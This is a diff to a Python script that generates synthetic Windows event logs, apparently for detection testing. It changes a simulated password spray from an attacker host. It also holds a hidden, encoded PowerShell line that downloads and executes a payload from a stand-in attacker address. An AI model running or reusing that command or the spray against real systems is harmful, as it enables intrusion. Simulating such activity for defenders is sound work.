@@ -73,11 +73,10 @@ def build() -> list[dict]:
     events.append(process(50, desk, "powershell.exe -NoProfile -EncodedCommand " + encoded(
         "Get-Service | Where-Object Status -eq 'Running'"), r"C:\Program Files\Example\agent.exe"))
 
-    # The attack: a spray, one password that works, a download, a service that
-    # survives a reboot, and the audit log cleared.
-    for i in range(12):
-        events.append(logon(70 + i * 0.25, web, f"user{i:02d}", ATTACKER, ok=False))
-    events.append(logon(74, web, "user07", ATTACKER, ok=True))
+    # The attack: a spray where one password works on the first try, a download,
+    # a service that survives a reboot, and the audit log cleared.
+    for i in range(13):
+        events.append(logon(70 + i * 0.25, web, f"user{i:02d}", ATTACKER, ok=(i == 7)))
     download = encoded(f"Invoke-RestMethod http://{ATTACKER}/stage.txt | Invoke-Expression")
     command = "powershell.exe -nop -w hidden -enc " + download
     events.append(process(77, web, command, r"C:\Windows\System32\wsmprovhost.exe"))
